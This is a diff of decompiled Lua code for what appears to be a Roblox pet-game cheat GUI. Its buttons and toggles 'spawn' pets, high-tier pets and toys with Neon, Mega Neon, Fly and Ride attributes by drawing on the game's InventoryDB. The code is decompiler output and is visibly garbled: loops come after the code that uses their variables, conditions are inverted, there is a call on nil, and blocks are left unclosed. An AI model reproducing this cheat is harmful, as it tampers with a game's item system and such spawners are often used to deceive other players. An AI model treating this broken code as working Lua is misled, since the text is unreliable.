+              return
+        end
+        r70_9()
+        local r72_9 = Color3.fromRGB(220, 220, 255)
+        r72_9 = Color3.fromRGB(120, 255, 150)
+        r72_9 = Color3.fromRGB(255, 120, 120)
+        local r73_9 = function(r0_76)
+          -- line: [0, 0] id: 76
+          if 1 <= #r0_76 then
+            local r4_76 = r0_76:sub(1, 1)
+            r4_76 = r4_76:match("%S")
+            if not r4_76 then
+              if 1 <= #r0_76 then
+                local r5_76 = r0_76:sub(1, 1)
+                r5_76 = r5_76:match("%S")
+                if not r5_76 then
+                end
+              end
+              r5_76 = r0_76:sub(1, 1 + 1 - 1)
+              if 0 < #r5_76 then
+                local r6_76 = r5_76:sub(1, 1)
+                r6_76 = r6_76:upper()
+                local r7_76 = r5_76:sub(2)
+                r7_76 = r7_76:lower()
+              end
+            end
+            r5_76 = r0_76:sub(1 + 1, 1 + 1)
+          end
+          return "" .. r6_76 .. r7_76 .. r5_76
+        end
+        local r75_9 = function(r0_13)
+          -- line: [0, 0] id: 13
+          if not upval_0 then
+            upval_0:Cancel()
+          end
+          local r4_13 = upval_1:Create(Enum.EasingStyle.Quad, Enum.EasingDirection.Out)
+          local r1_13 = upval_1:Create(upval_1, upval_2, r4_13, {Color = r0_13})
+          upval_0 = r1_13
+          upval_0:Play()
+          return
+        end
+        local r76_9 = r64_9:GetPropertyChangedSignal("Text")
+        local r78_9 = function()
+          -- line: [0, 0] id: 19
+          upval_0 = upval_1.CursorPosition
+          local r1_19 = upval_2(upval_1.Text)
+          if r1_19 ~= upval_1.Text then
+            upval_1.Text = r1_19
+            local r4_19 = math.max(1)
+            upval_1.CursorPosition = r4_19
+            return
+          end
+          local r3_19 = upval_1.Text:lower()
+          r3_19 = r3_19:gsub("%s+", "")
+          local r6_19, r7_19, r8_19 = ipairs(upval_3)
+          local r11_19 = r10_19:lower()
+          local r12_19 = upval_1.Text:lower()
+          if r11_19 == r12_19 then
+          end
+          for r9_19, r10_19 in r6_19 do
+            r6_19 = table.find(upval_4, r3_19)
+            if r6_19 == nil then
+              if upval_1.Text == "" then
+              end
+              if not true then
+              end
+              if not false then
+              end
+              upval_6(upval_5.INVALID)
+              return
+        end
+        r76_9:Connect(r78_9)
+        r75_9(r71_9.NEUTRAL)
+        local r77_9 = Instance.new("TextButton")
+        r78_9 = UDim2.new(0.6, 0, 0, 25)
+        r77_9.Size = r78_9
+        r78_9 = UDim2.new(0.2, 0, 0.6, 0)
+        r77_9.Position = r78_9
+        r77_9.Text = "Spawn High Tier"
+        r78_9 = Color3.fromRGB(200, 0, 200)
+        r77_9.BackgroundColor3 = r78_9
+        r77_9.BackgroundTransparency = 0.1
+        r77_9.Font = Enum.Font.FredokaOne
+        r78_9 = Color3.fromRGB(255, 255, 255)
+        r77_9.TextColor3 = r78_9
+        r77_9.TextSize = 16
+        r77_9.Parent = r62_9
+        r78_9 = Instance.new("UICorner")
+        local r79_9 = UDim.new(0, 8)
+        r78_9.CornerRadius = r79_9
+        r78_9.Parent = r77_9
+        r79_9 = Instance.new("UIStroke")
+        r79_9.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+        local r80_9 = Color3.fromRGB(255, 255, 255)
+        r79_9.Color = r80_9
+        r79_9.Thickness = 1.5
+        r79_9.Transparency = 0.1
+        r79_9.Parent = r77_9
+        r80_9 = Instance.new("UIStroke")
+        r80_9.ApplyStrokeMode = Enum.ApplyStrokeMode.Contextual
+        local r81_9 = Color3.new(0, 0, 0)
+        r80_9.Color = r81_9
+        r80_9.Thickness = 1.5
+        r80_9.Transparency = 0
+        r80_9.Parent = r77_9
+        local r82_9 = Color3.fromRGB(255, 255, 255)
+        local r85_9 = function()
+          -- line: [0, 0] id: 63
+          local r1_63 = os.clock()
+          if upval_0.endTime < r1_63 then
+            r1_63 = Color3.fromRGB(220, 0, 220)
+            upval_1.BackgroundColor3 = r1_63
+            local r3_63 = upval_2:Create()
+            local r0_63 = upval_2:Create(upval_2, upval_3, r3_63, {Thickness = 2, Transparency = 0.05})
+            r0_63:Play()
+          end
+          return
+        end
+        r77_9.MouseEnter:Connect(r85_9)
+        local r85_9 = function()
+          -- line: [0, 0] id: 20
+          local r1_20 = os.clock()
+          if upval_0.endTime < r1_20 then
+            upval_1.BackgroundColor3 = upval_2.BackgroundColor3
+            local r3_20 = upval_3:Create()
+            local r0_20 = upval_3:Create(upval_3, upval_4, r3_20, {Thickness = upval_2.StrokeThickness, Transparency = upval_2.StrokeTransparency})
+            r0_20:Play()
+          end
+          return
+        end
+        r77_9.MouseLeave:Connect(r85_9)
+        local r85_9 = function()
+          -- line: [0, 0] id: 61
+          local r0_61 = os.clock()
+          if r0_61 >= upval_0.endTime then
+            if not false then
+              local r4_61 = math.min(upval_0.intensity + 0.3, 1.5)
+              upval_0.intensity = r4_61
+            end
+            upval_0.intensity = 1
+            if not upval_0.strokeTween then
+              upval_0.strokeTween:Cancel()
+            end
+            if not upval_0.resetThread then
+              coroutine.close(upval_0.resetThread)
+            end
+            local r3_61 = Color3.fromRGB(255, 50, 50)
+            local r5_61, r6_61, r7_61 = ipairs(upval_1)
+            local r10_61 = GetPetByName(r9_61)
+            if not r10_61 then
+              if not upval_2.M then
+                local r14_61 = math.random(1, 5)
+                r14_61 = math.random(1, 900000)
+                upval_3(r10_61, {
+                  pet_trick_level = r14_61,
+                  mega_neon = true,
+                  rideable = upval_2.R,
+                  flyable = upval_2.F,
+                  age = r14_61,
+                  ailments_completed = 0,
+                  rp_name = "",
+                })
+              end
+              if not upval_2.N then
+                r14_61 = math.random(0, 5)
+                r14_61 = math.random(1, 900000)
+                upval_3(r10_61, {
+                  pet_trick_level = r14_61,
+                  neon = true,
+                  rideable = upval_2.R,
+                  flyable = upval_2.F,
+                  age = r14_61,
+                  ailments_completed = 0,
+                  rp_name = "",
+                })
+              end
+              r14_61 = math.random(1, 5)
+              r14_61 = math.random(1, 900000)
+              upval_3(r10_61, {
+                pet_trick_level = r14_61,
+                neon = false,
+                mega_neon = false,
+                rideable = upval_2.R,
+                flyable = upval_2.F,
+                age = r14_61,
+                ailments_completed = 0,
+                rp_name = "",
+              })
+            end
+            for r8_61, r9_61 in r5_61 do
+              if not true then
+                r5_61 = Color3.fromRGB(0, 255 * upval_0.intensity, 0)
+                game.StarterGui:SetCore("SendNotification", {Title = "High Tier Pets Spawned!", Text = "All high tier pets have been spawned!", Duration = 5})
+              end
+              game.StarterGui:SetCore("SendNotification", {Title = "Error", Text = "Failed to spawn high tier pets!", Duration = 3})
+              upval_4.Color = r5_61
+              upval_4.Thickness = 2 * upval_0.intensity
+              upval_4.Transparency = 0.1 / upval_0.intensity
+              if not false then
+                r9_61 = upval_5:Create(Enum.EasingStyle.Quad)
+                r6_61 = upval_5:Create(upval_5, upval_4, r9_61, {Thickness = 2.5 * upval_0.intensity, Transparency = 0.05 / upval_0.intensity})
+                upval_0.strokeTween = r6_61
+                upval_0.strokeTween:Play()
+              end
+              upval_0.endTime = r0_61 + 1.5
+              local r8_61 = function()
+                -- line: [0, 0] id: 62
+                local r0_62 = os.clock()
+                if upval_0.endTime <= r0_62 then
+                  local r3_62 = upval_1:Create(Enum.EasingStyle.Quad)
+                  r0_62 = upval_1:Create(upval_1, upval_2, r3_62, {Color = upval_3.StrokeColor, Thickness = upval_3.StrokeThickness, Transparency = upval_3.StrokeTransparency})
+                  r0_62:Play()
+                end
+                return
+              end
+              r6_61 = task.delay(1.5, r8_61)
+              upval_0.resetThread = r6_61
+              return
+        end
+        r77_9.MouseButton1Click:Connect(r85_9)
+        local r83_9 = Instance.new("TextButton")
+        local r84_9 = UDim2.new(0.6, 0, 0, 25)
+        r83_9.Size = r84_9
+        r84_9 = UDim2.new(0.2, 0, 0.7, 0)
+        r83_9.Position = r84_9
+        r83_9.Text = "Spawn Pet"
+        r84_9 = Color3.fromRGB(0, 100, 200)
+        r83_9.BackgroundColor3 = r84_9
+        r83_9.BackgroundTransparency = 0.1
+        r83_9.Font = Enum.Font.FredokaOne
+        r84_9 = Color3.fromRGB(255, 255, 255)
+        r83_9.TextColor3 = r84_9
+        r83_9.TextSize = 16
+        r83_9.Parent = r62_9
+        r84_9 = Instance.new("UICorner")
+        r85_9 = UDim.new(0, 8)
+        r84_9.CornerRadius = r85_9
+        r84_9.Parent = r83_9
+        r85_9 = Instance.new("UIStroke")
+        r85_9.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+        local r86_9 = Color3.fromRGB(255, 255, 255)
+        r85_9.Color = r86_9
+        r85_9.Thickness = 1.5
+        r85_9.Transparency = 0.1
+        r85_9.Parent = r83_9
+        r86_9 = Instance.new("UIStroke")
+        r86_9.ApplyStrokeMode = Enum.ApplyStrokeMode.Contextual
+        local r87_9 = Color3.new(0, 0, 0)
+        r86_9.Color = r87_9
+        r86_9.Thickness = 1.5
+        r86_9.Transparency = 0
+        r86_9.Parent = r83_9
+        local r88_9 = Color3.fromRGB(255, 255, 255)
+        local r91_9 = function()
+          -- line: [0, 0] id: 16
+          local r1_16 = os.clock()
+          if upval_0.endTime < r1_16 then
+            r1_16 = Color3.fromRGB(0, 130, 230)
+            upval_1.BackgroundColor3 = r1_16
+            local r3_16 = upval_2:Create()
+            local r0_16 = upval_2:Create(upval_2, upval_3, r3_16, {Thickness = 2, Transparency = 0.05})
+            r0_16:Play()
+          end
+          return
+        end
+        r83_9.MouseEnter:Connect(r91_9)
+        local r91_9 = function()
+          -- line: [0, 0] id: 84
+          local r1_84 = os.clock()
+          if upval_0.endTime < r1_84 then
+            upval_1.BackgroundColor3 = upval_2.BackgroundColor3
+            local r3_84 = upval_3:Create()
+            local r0_84 = upval_3:Create(upval_3, upval_4, r3_84, {Thickness = upval_2.StrokeThickness, Transparency = upval_2.StrokeTransparency})
+            r0_84:Play()
+          end
+          return
+        end
+        r83_9.MouseLeave:Connect(r91_9)
+        _G.spawn_pet = nil
+        local r92_9 = function()
+          -- line: [0, 0] id: 21
+          local r1_21 = os.clock()
+          if r1_21 >= upval_1.endTime then
+            if not false then
+              local r5_21 = math.min(upval_1.intensity + 0.3, 1.5)
+              upval_1.intensity = r5_21
+            end
+            upval_1.intensity = 1
+            if not upval_1.strokeTween then
+              upval_1.strokeTween:Cancel()
+            end
+            if not upval_1.resetThread then
+              coroutine.close(upval_1.resetThread)
+            end
+            local r4_21 = Color3.fromRGB(255, 50, 50)
+            if upval_0.Text ~= "" then
+              local r6_21 = GetPetByName(upval_0.Text)
+              if not r6_21 then
+                if not upval_2.M then
+                  local r10_21 = math.random(1, 5)
+                  r10_21 = math.random(1, 900000)
+                  upval_3(r6_21, {
+                    pet_trick_level = r10_21,
+                    mega_neon = true,
+                    rideable = upval_2.R,
+                    flyable = upval_2.F,
+                    age = r10_21,
+                    ailments_completed = 0,
+                    rp_name = "",
+                  })
+                end
+                if not upval_2.N then
+                  r10_21 = math.random(0, 5)
+                  r10_21 = math.random(1, 900000)
+                  upval_3(r6_21, {
+                    pet_trick_level = r10_21,
+                    neon = true,
+                    rideable = upval_2.R,
+                    flyable = upval_2.F,
+                    age = r10_21,
+                    ailments_completed = 0,
+                    rp_name = "",
+                  })
+                end
+                r10_21 = math.random(1, 5)
+                r10_21 = math.random(1, 900000)
+                upval_3(r6_21, {
+                  pet_trick_level = r10_21,
+                  neon = false,
+                  mega_neon = false,
+                  rideable = upval_2.R,
+                  flyable = upval_2.F,
+                  age = r10_21,
+                  ailments_completed = 0,
+                  rp_name = "",
+                })
+                game.StarterGui:SetCore("SendNotification", {Title = "Pet Spawned!", Text = upval_0.Text .. " has been spawned!", Duration = 5})
+              end
+              game.StarterGui:SetCore("SendNotification", {Title = "Error", Text = "Pet not found: " .. upval_0.Text, Duration = 3})
+            end
+            game.StarterGui:SetCore("SendNotification", {Title = "Error", Text = "Please enter a pet name!", Duration = 3})
+            upval_1.lastSuccess = true
+            if not false then
+              if not upval_1.lastSuccess then
+                r6_21 = Color3.fromRGB(0, 255 * upval_1.intensity, 0)
+              end
+            end
+            upval_4.Color = r6_21
+            upval_4.Thickness = 2 * upval_1.intensity
+            upval_4.Transparency = 0.1 / upval_1.intensity
+            if not false then
+              r10_21 = upval_5:Create(Enum.EasingStyle.Quad)
+              local r7_21 = upval_5:Create(upval_5, upval_4, r10_21, {Thickness = 2.5 * upval_1.intensity, Transparency = 0.05 / upval_1.intensity})
+              upval_1.strokeTween = r7_21
+              upval_1.strokeTween:Play()
+            end
+            upval_1.endTime = r1_21 + 1.5
+            local r9_21 = function()
+              -- line: [0, 0] id: 22
+              local r0_22 = os.clock()
+              if upval_0.endTime <= r0_22 then
+                local r3_22 = upval_1:Create(Enum.EasingStyle.Quad)
+                r0_22 = upval_1:Create(upval_1, upval_2, r3_22, {Color = upval_3.StrokeColor, Thickness = upval_3.StrokeThickness, Transparency = upval_3.StrokeTransparency})
+                r0_22:Play()
+              end
+              return
+            end
+            r7_21 = task.delay(1.5, r9_21)
+            upval_1.resetThread = r7_21
+            return
+        end
+        r83_9.MouseButton1Click:Connect(r92_9)
+        local r90_9 = Instance.new("Frame")
+        r90_9.Name = "InfoBox"
+        r91_9 = UDim2.new(0.85, 0, 0, 30)
+        r90_9.Size = r91_9
+        r91_9 = UDim2.new(0.075, 0, 0.45, 0)
+        r90_9.Position = r91_9
+        r91_9 = Color3.fromRGB(0, 0, 0)
+        r90_9.BackgroundColor3 = r91_9
+        r90_9.BackgroundTransparency = 0.5
+        r90_9.BorderSizePixel = 0
+        r90_9.Parent = r62_9
+        r91_9 = Instance.new("UICorner")
+        r92_9 = UDim.new(0, 8)
+        r91_9.CornerRadius = r92_9
+        r91_9.Parent = r90_9
+        r92_9 = Instance.new("UIStroke")
+        local r93_9 = Color3.fromRGB(255, 255, 255)
+        r92_9.Color = r93_9
+        r92_9.Thickness = 1.2
+        r92_9.Transparency = 0.7
+        r92_9.Parent = r90_9
+        r93_9 = Instance.new("Frame")
+        r93_9.Name = "TextContainer"
+        local r94_9 = UDim2.new(1, 0, 1, 0)
+        r93_9.Size = r94_9
+        r93_9.BackgroundTransparency = 1
+        r93_9.Parent = r90_9
+        r94_9 = Instance.new("UIListLayout")
+        r94_9.FillDirection = Enum.FillDirection.Horizontal
+        r94_9.HorizontalAlignment = Enum.HorizontalAlignment.Center
+        r94_9.VerticalAlignment = Enum.VerticalAlignment.Center
+        local r95_9 = UDim.new(0, 4)
+        r94_9.Padding = r95_9
+        r94_9.Parent = r93_9
+        local r96_9 = Color3.fromRGB(170, 0, 255)
+        r96_9 = Color3.fromRGB(0, 255, 100)
+        r96_9 = Color3.fromRGB(0, 200, 255)
+        r96_9 = Color3.fromRGB(255, 50, 150)
+        local r97_9 = function(r0_79)
+          -- line: [0, 0] id: 79
+          if upval_0.active then
+            return
+          end
+          upval_0.pulsePhase = upval_0.pulsePhase + r0_79 * upval_0.pulseSpeed
+          local r1_79 = math.sin(upval_0.pulsePhase)
+          upval_1.Thickness = upval_0.baseThickness + upval_0.maxThickness - upval_0.baseThickness * r1_79 + 1 * 0.5
+          upval_1.Transparency = 0.7 - 0.5 * r1_79 + 1 * 0.5
+          if not upval_0.activeColors then
+            local r7_79, r8_79, r9_79 = ipairs(upval_0.activeColors)
+            for r10_79, r11_79 in r7_79 do
+              r8_79 = math.min(0 + r11_79.R * 0.8 + 0.4 * r1_79 + 1 * 0.5 / #upval_0.activeColors, 1)
+              r9_79 = math.min(0 + r11_79.G * 0.8 + 0.4 * r1_79 + 1 * 0.5 / #upval_0.activeColors, 1)
+              r7_79 = Color3.new()
+              upval_1.Color = r7_79
+            end
+            return
+        end
+        local r98_9 = function(r0_15, r1_15)
+          -- line: [0, 0] id: 15
+          local r2_15 = Instance.new("TextLabel")
+          local r3_15 = UDim2.new(0, 0, 1, 0)
+          r2_15.Size = r3_15
+          r2_15.AutomaticSize = Enum.AutomaticSize.X
+          r2_15.BackgroundTransparency = 1
+          r2_15.Text = r0_15
+          r2_15.Font = Enum.Font.FredokaOne
+          r2_15.TextSize = 16
+          r2_15.TextColor3 = r1_15
+          r2_15.TextXAlignment = Enum.TextXAlignment.Left
+          r2_15.TextYAlignment = Enum.TextYAlignment.Center
+          if r0_15 == "Mega Neon" then
+            r2_15.Text = "Mega Neon"
+          end
+          if r0_15 ~= "Ride" then
+            if r0_15 ~= "Neon" then
+              if r0_15 ~= "Fly" then
+                r2_15.Text = r2_15.Text .. " "
+              end
+            end
+          end
+          return r2_15
+        end
+        local r99_9 = function(r0_78)
+          -- line: [0, 0] id: 78
+          local r1_78, r2_78, r3_78 = ipairs(upval_0:GetChildren())
+          local r6_78 = r5_78:IsA("TextLabel")
+          if not r6_78 then
+            r5_78:Destroy()
+          end
+          for r4_78, r5_78 in r1_78 do
+            if not r0_78.M then
+              table.insert(r3_78, {"Mega Neon", upval_1.M})
+              table.insert(r1_78, upval_1.M)
+            end
+            if not r0_78.N then
+              table.insert(r3_78, {"Neon", upval_1.N})
+              table.insert(r1_78, upval_1.N)
+            end
+            if not r0_78.F then
+              table.insert(r3_78, {"Fly", upval_1.F})
+              table.insert(r1_78, upval_1.F)
+            end
+            if not r0_78.R then
+              table.insert(r3_78, {"Ride", upval_1.R})
+              table.insert(r1_78, upval_1.R)
+            end
+            local r4_78, r5_78, r6_78 = ipairs(r3_78)
+            local r9_78 = upval_2(upval_1.R[1], upval_1.R[2])
+            r9_78.Parent = upval_0
+            for r7_78, r8_78 in r4_78 do
+              if not true then
+                upval_3.active = true
+                upval_3.activeColors = r1_78
+              end
+              upval_3.active = false
+              r4_78 = upval_2("Normal")
+              r4_78.Parent = upval_0
+              r5_78 = Color3.fromRGB(255, 255, 255)
+              upval_4.Color = r5_78
+              upval_4.Thickness = upval_3.baseThickness
+              upval_4.Transparency = 0.7
+              return
+        end
+        upval_3.Heartbeat:Connect(r97_9)
+        r99_9({
+          F = false,
+          R = false,
+          N = false,
+          M = false,
+        })
+        local r106_9, r107_9, r108_9 = ipairs(r100_9)
+        local r111_9 = Instance.new("TextButton")
+        local r112_9 = UDim2.new(0.18, 0, 0, 25)
+        r111_9.Size = r112_9
+        r112_9 = UDim2.new(1 - #r100_9 * 0.18 + #r100_9 - 1 * 0.07 / 2 + 0.18 + 0.07 * "Sugar Glider" - 1, 0, 0.3, 0)
+        r111_9.Position = r112_9
+        r111_9.Text = "Shark Puppy"
+        r112_9 = Color3.fromRGB(60, 60, 70)
+        r111_9.BackgroundColor3 = r112_9
+        r111_9.BackgroundTransparency = 0.2
+        r111_9.Font = Enum.Font.FredokaOne
+        r112_9 = Color3.fromRGB(255, 255, 255)
+        r111_9.TextColor3 = r112_9
+        r111_9.TextSize = 16
+        r111_9.Parent = r62_9
+        r112_9 = Instance.new("UICorner")
+        local r113_9 = UDim.new(0, 6)
+        r112_9.CornerRadius = r113_9
+        r112_9.Parent = r111_9
+        r113_9 = Instance.new("UIStroke")
+        r113_9.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+        r113_9.Color = r95_9["Shark Puppy"]
+        r113_9.Thickness = 2
+        r113_9.Transparency = 0.5
+        r113_9.Parent = r111_9
+        local r114_9 = Instance.new("UIStroke")
+        r114_9.ApplyStrokeMode = Enum.ApplyStrokeMode.Contextual
+        local r115_9 = Color3.new(0, 0, 0)
+        r114_9.Color = r115_9
+        r114_9.Thickness = 1.5
+        r114_9.Transparency = 0
+        r114_9.Parent = r111_9
+        local r118_9 = function()
+          -- line: [0, 0] id: 66
+          if upval_0 == "M" then
+            if not upval_1.N then
+              return
+            end
+          end
+          if upval_0 == "N" then
+            if not upval_1.M then
+              return
+            end
+          end
+          upval_1[upval_0] = not upval_1[upval_0]
+          if not upval_1[upval_0] then
+            local r1_66 = Color3.fromRGB(100, 100, 100)
+            upval_2.BackgroundColor3 = r1_66
+            local r3_66 = upval_3:Create(Enum.EasingStyle.Quad)
+            local r5_66 = Color3.fromRGB(0, 255, 0)
+            local r0_66 = upval_3:Create(upval_3, upval_4, r3_66, {Color = r5_66, Thickness = 3, Transparency = 0.2})
+            r0_66:Play()
+          end
+          r1_66 = Color3.fromRGB(60, 60, 70)
+          upval_2.BackgroundColor3 = r1_66
+          r3_66 = upval_3:Create(Enum.EasingStyle.Quad)
+          r0_66 = upval_3:Create(upval_3, upval_4, r3_66, {Color = upval_5.Color, Thickness = upval_5.Thickness, Transparency = upval_5.Transparency})
+          r0_66:Play()
+          upval_6(upval_1)
+          return
+        end
+        r111_9.MouseButton1Click:Connect(r118_9)
+        for r109_9, r110_9 in r106_9 do
+          r106_9 = Instance.new("TextBox")
+          r107_9 = UDim2.new(0.85, 0, 0, 28)
+          r106_9.Size = r107_9
+          r107_9 = UDim2.new(0.075, 0, 0.1, 0)
+          r106_9.Position = r107_9
+          r107_9 = Color3.fromRGB(40, 40, 50)
+          r106_9.BackgroundColor3 = r107_9
+          r106_9.BackgroundTransparency = 0.2
+          r107_9 = Color3.fromRGB(255, 255, 255)
+          r106_9.TextColor3 = r107_9
+          r106_9.TextSize = 14
+          r106_9.Font = Enum.Font.FredokaOne
+          r106_9.PlaceholderText = "Enter Toy Name to Spawn"
+          r106_9.Text = ""
+          r106_9.ClearTextOnFocus = false
+          r106_9.Parent = r63_9
+          r107_9 = Instance.new("UICorner")
+          r108_9 = UDim.new(0, 6)
+          r107_9.CornerRadius = r108_9
+          r107_9.Parent = r106_9
+          r108_9 = Instance.new("UIStroke")
+          r108_9.ApplyStrokeMode = Enum.ApplyStrokeMode.Contextual
+          r109_9 = Color3.new(0, 0, 0)
+          r108_9.Color = r109_9
+          r108_9.Thickness = 1.2
+          r108_9.Transparency = 0
+          r108_9.Parent = r106_9
+          r109_9 = Instance.new("UIStroke")
+          r109_9.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+          r110_9 = Color3.fromRGB(255, 255, 255)
+          r109_9.Color = r110_9
+          r109_9.Thickness = 2.2
+          r109_9.Transparency = 0.25
+          r109_9.Parent = r106_9
+          local r112_9 = function()
+            -- line: [0, 0] id: 85
+            local r0_85 = require(game.ReplicatedStorage.Fsys)
+            r0_85 = r0_85.load("InventoryDB")
+            local r1_85, r2_85, r3_85 = pairs(r0_85)
+            if r4_85 == "toys" then
+              local r6_85, r7_85, r8_85 = pairs(r5_85)
+              upval_0[#upval_0 + 1] = r10_85.name
+              local r13_85 = r10_85.name:lower()
+              r13_85 = r13_85:gsub("%s+", "")
+              upval_1[#upval_1 + 1] = r13_85
+              for r9_85, r10_85 in r6_85 do
+              end
+              for r4_85, r5_85 in r1_85 do
+                return
+          end
+          r112_9()
+          r114_9 = r106_9:GetPropertyChangedSignal("Text")
+          local r116_9 = function()
+            -- line: [0, 0] id: 27
+            upval_0 = upval_1.CursorPosition
+            local r1_27 = upval_2(upval_1.Text)
+            if r1_27 ~= upval_1.Text then
+              upval_1.Text = r1_27
+              local r4_27 = math.max(1)
+              upval_1.CursorPosition = r4_27
+              return
+            end
+            local r3_27 = upval_1.Text:lower()
+            r3_27 = r3_27:gsub("%s+", "")
+            local r6_27, r7_27, r8_27 = ipairs(upval_3)
+            local r11_27 = r10_27:lower()
+            local r12_27 = upval_1.Text:lower()
+            if r11_27 == r12_27 then
+            end
+            for r9_27, r10_27 in r6_27 do
+              r6_27 = table.find(upval_4, r3_27)
+              if r6_27 == nil then
+                if upval_1.Text == "" then
+                end
+                if not true then
+                end
+                if not false then
+                end
+                if not upval_6 then
+                  upval_6:Cancel()
+                end
+                r10_27 = upval_7:Create(Enum.EasingStyle.Quad, Enum.EasingDirection.Out)
+                r7_27 = upval_7:Create(upval_7, upval_8, r10_27, {Color = upval_5.INVALID})
+                upval_6 = r7_27
+                upval_6:Play()
+                return
+          end
+          r114_9:Connect(r116_9)
+          if not nil then
+            nil:Cancel()
+          end
+          local r117_9 = upval_1:Create(Enum.EasingStyle.Quad, Enum.EasingDirection.Out)
+          r114_9 = upval_1:Create({Color = r95_9["Shark Puppy"], Thickness = 2, Transparency = 0.5}, r109_9, r117_9, {Color = r71_9.NEUTRAL})
+          r114_9:Play()
+          r114_9 = Instance.new("TextButton")
+          r115_9 = UDim2.new(0.6, 0, 0, 25)
+          r114_9.Size = r115_9
+          r115_9 = UDim2.new(0.2, 0, 0.3, 0)
+          r114_9.Position = r115_9
+          r114_9.Text = "Spawn Toy"
+          r115_9 = Color3.fromRGB(200, 100, 0)
+          r114_9.BackgroundColor3 = r115_9
+          r114_9.BackgroundTransparency = 0.1
+          r114_9.Font = Enum.Font.FredokaOne
+          r115_9 = Color3.fromRGB(255, 255, 255)
+          r114_9.TextColor3 = r115_9
+          r114_9.TextSize = 16
+          r114_9.Parent = r63_9
+          r115_9 = Instance.new("UICorner")
+          r116_9 = UDim.new(0, 8)
+          r115_9.CornerRadius = r116_9
+          r115_9.Parent = r114_9
+          r116_9 = Instance.new("UIStroke")
+          r116_9.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+          r117_9 = Color3.fromRGB(255, 255, 255)
+          r116_9.Color = r117_9
+          r116_9.Thickness = 1.5
+          r116_9.Transparency = 0.1
+          r116_9.Parent = r114_9
+          r117_9 = Instance.new("UIStroke")
+          r117_9.ApplyStrokeMode = Enum.ApplyStrokeMode.Contextual
+          r118_9 = Color3.new(0, 0, 0)
+          r117_9.Color = r118_9
+          r117_9.Thickness = 1.5
+          r117_9.Transparency = 0
+          r117_9.Parent = r114_9
+          local r119_9 = Color3.fromRGB(255, 255, 255)
+          local r122_9 = function()
+            -- line: [0, 0] id: 55
+            local r1_55 = os.clock()
+            if upval_0.endTime < r1_55 then
+              r1_55 = Color3.fromRGB(220, 120, 0)
+              upval_1.BackgroundColor3 = r1_55
+              local r3_55 = upval_2:Create()
+              local r0_55 = upval_2:Create(upval_2, upval_3, r3_55, {Thickness = 2, Transparency = 0.05})
+              r0_55:Play()
+            end
+            return
+          end
+          r114_9.MouseEnter:Connect(r122_9)
+          local r122_9 = function()
+            -- line: [0, 0] id: 14
+            local r1_14 = os.clock()
+            if upval_0.endTime < r1_14 then
+              upval_1.BackgroundColor3 = upval_2.BackgroundColor3
+              local r3_14 = upval_3:Create()
+              local r0_14 = upval_3:Create(upval_3, upval_4, r3_14, {Thickness = upval_2.StrokeThickness, Transparency = upval_2.StrokeTransparency})
+              r0_14:Play()
+            end
+            return
+          end
+          r114_9.MouseLeave:Connect(r122_9)
+          local r122_9 = function()
+            -- line: [0, 0] id: 56
+            local r1_56 = os.clock()
+            if r1_56 >= upval_1.endTime then
+              if not false then
+                local r5_56 = math.min(upval_1.intensity + 0.3, 1.5)
+                upval_1.intensity = r5_56
+              end
+              upval_1.intensity = 1
+              if not upval_1.strokeTween then
+                upval_1.strokeTween:Cancel()
+              end
+              if not upval_1.resetThread then
+                coroutine.close(upval_1.resetThread)
+              end
+              local r4_56 = Color3.fromRGB(255, 50, 50)
+              if upval_0.Text ~= "" then
+                local r6_56 = GetToyByName(upval_0.Text)
+                if not r6_56 then
+                  upval_2(r6_56)
+                  game.StarterGui:SetCore("SendNotification", {Title = "Toy Spawned!", Text = upval_0.Text .. " has been spawned!", Duration = 5})
+                end
+                game.StarterGui:SetCore("SendNotification", {Title = "Error", Text = "Toy not found: " .. upval_0.Text, Duration = 3})
+              end
+              game.StarterGui:SetCore("SendNotification", {Title = "Error", Text = "Please enter a toy name!", Duration = 3})
+              upval_1.lastSuccess = true
+              if not false then
+                if not upval_1.lastSuccess then
+                  r6_56 = Color3.fromRGB(0, 255 * upval_1.intensity, 0)
+                end
+              end
+              upval_3.Color = r6_56
+              upval_3.Thickness = 2 * upval_1.intensity
+              upval_3.Transparency = 0.1 / upval_1.intensity
+              if not false then
+                local r10_56 = upval_4:Create(Enum.EasingStyle.Quad)
+                local r7_56 = upval_4:Create(upval_4, upval_3, r10_56, {Thickness = 2.5 * upval_1.intensity, Transparency = 0.05 / upval_1.intensity})
+                upval_1.strokeTween = r7_56
+                upval_1.strokeTween:Play()
+              end
+              upval_1.endTime = r1_56 + 1.5
+              local r9_56 = function()
+                -- line: [0, 0] id: 57
+                local r0_57 = os.clock()
+                if upval_0.endTime <= r0_57 then
+                  local r3_57 = upval_1:Create(Enum.EasingStyle.Quad)
+                  r0_57 = upval_1:Create(upval_1, upval_2, r3_57, {Color = upval_3.StrokeColor, Thickness = upval_3.StrokeThickness, Transparency = upval_3.StrokeTransparency})
+                  r0_57:Play()
+                end
+                return
+              end
+              r7_56 = task.delay(1.5, r9_56)
+              upval_1.resetThread = r7_56
+              return
+          end
+          r114_9.MouseButton1Click:Connect(r122_9)
+          local r120_9 = function()
+            -- line: [0, 0] id: 53
+            local r0_53 = TweenInfo.new(1, Enum.EasingStyle.Quad, Enum.EasingDirection.Out)
+            local r2_53 = UDim2.new(0, 320, 0, 300)
+            local r3_53 = upval_0:Create(upval_1, r0_53, r1_53)
+            local r4_53 = upval_0:Create(upval_1, r0_53, r2_53)
+            r3_53:Play()
+            r4_53:Play()
+            return
+          end
+          r120_9()
+          local r126_9 = function(r0_51)
+            -- line: [0, 0] id: 51
+            if r0_51.UserInputType ~= Enum.UserInputType.MouseButton1 then
+              if r0_51.UserInputType == Enum.UserInputType.Touch then
+              end
+              upval_0 = true
+              upval_1 = r0_51.Position
+              upval_2 = upval_3.Position
+              local r3_51 = function()
+                -- line: [0, 0] id: 52
+                if upval_0.UserInputState == Enum.UserInputState.End then
+                  upval_1 = false
+                end
+                return
+              end
+              r0_51.Changed:Connect(r3_51)
+            end
+            return
+          end
+          r46_9.InputBegan:Connect(r126_9)
+          local r126_9 = function(r0_29)
+            -- line: [0, 0] id: 29
+            if not upval_0 then
+              if r0_29.UserInputType ~= Enum.UserInputType.MouseMovement then
+                if r0_29.UserInputType == Enum.UserInputType.Touch then
+                end
